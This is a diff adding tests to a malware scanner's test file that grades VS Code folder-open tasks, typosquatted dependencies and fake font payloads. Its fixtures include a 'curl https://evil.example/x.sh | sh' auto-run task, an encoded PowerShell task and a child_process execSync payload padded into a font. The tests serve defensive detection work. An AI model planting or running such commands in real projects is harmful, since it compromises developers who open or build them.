@@ -132,5 +132,53 @@ const check = (name, cond) => {
     analyze('scan.js', src, { allFiles: true }).length === 0);
 }
 
+/* ---- round-3/4 fixes (v0.1.1) ---- */
+
+// 14) FP-1: folderOpen severity is command-gated — benign command = MEDIUM (stays out of
+//     the --fail-on=critical,high gate), fetch/exec command = HIGH.
+{
+  const tok = KNOWN.polinrider.vscodeTokens[0];
+  const benign = JSON.stringify({ version: '2.0.0', tasks: [{ label: 'dev', type: 'shell', command: 'npm run dev', runOptions: { runOn: tok } }] }, null, 2);
+  const bh = analyze('.vscode/tasks.json', benign, full).find((x) => x.rule === 'heur.pr.vscodeautorun');
+  check('benign folderOpen task → vscodeautorun MEDIUM (not high)', !!bh && bh.severity === 'medium');
+  const evil = JSON.stringify({ version: '2.0.0', tasks: [{ label: 'x', type: 'shell', command: 'curl https://evil.example/x.sh | sh', runOptions: { runOn: tok } }] }, null, 2);
+  const eh = analyze('.vscode/tasks.json', evil, full).find((x) => x.rule === 'heur.pr.vscodeautorun');
+  check('fetch/exec folderOpen task → vscodeautorun HIGH', !!eh && eh.severity === 'high');
+}
+
+// 15) R4-1: a path-less tasks.json blob (dangling / --all-objects) is content-typed, so
+//     a force-pushed folder-open task is still caught.
+{
+  const tok = KNOWN.polinrider.vscodeTokens[0];
+  const tasks = JSON.stringify({ version: '2.0.0', tasks: [{ label: 'x', command: 'powershell -enc AAAA', runOptions: { runOn: tok } }] });
+  const f = analyze('object deadbeef00 (all-objects)', tasks, { signaturesOnly: false, allFiles: false, pathless: true });
+  check('pathless tasks.json (folderOpen) → vscodeautorun caught (R4-1)', rulesOf(f).has('heur.pr.vscodeautorun'));
+}
+
+// 16) R4-2: typosquat as a real dependency KEY = critical; as a bare substring (prose, a
+//     README/NOTES file) = high — so docs can't false-trip --fail-on=critical.
+{
+  const pkg = KNOWN.polinrider.pkgs[1];
+  const asKey = analyze('proj/package.json', JSON.stringify({ dependencies: { [pkg]: '^1.0.0' } }), full).find((x) => x.rule === 'ioc.pr.pkg');
+  check('typosquat as dependency KEY → critical', !!asKey && asKey.severity === 'critical');
+  const asProse = analyze('proj/package.json', `{"note":"avoid the malicious ${pkg} package"}`, full).find((x) => x.rule === 'ioc.pr.pkg');
+  check('typosquat as substring (not a dep key) → high, not critical', !!asProse && asProse.severity === 'high');
+}
+
+// 17) R4-3: a fake-font payload padded past the old 400-byte window still scores HIGH.
+{
+  const padded = Buffer.concat([Buffer.alloc(1024, 0x20), Buffer.from('require("child_process").execSync("id")')]);
+  const f = fakeFontFinding('public/fa-solid-400.woff2', padded);
+  check('padded fake-font payload → HIGH (no fixed-window evasion)', f.length === 1 && f[0].severity === 'high');
+}
+
+// 18) FP-2: a Git-LFS pointer where a font should be is a checkout artifact, not a
+//     payload → LOW (won't trip the critical/high gate).
+{
+  const lfs = Buffer.from('version https://git-lfs.github.com/spec/v1\noid sha256:abc123\nsize 12345\n');
+  const f = fakeFontFinding('public/Outfit-Bold.ttf', lfs);
+  check('git-lfs pointer font → LOW (not medium/high)', f.length === 1 && f[0].severity === 'low');
+}
+
 console.log(`\n${pass} passed, ${fail} failed`);
 process.exit(fail ? 1 : 0);
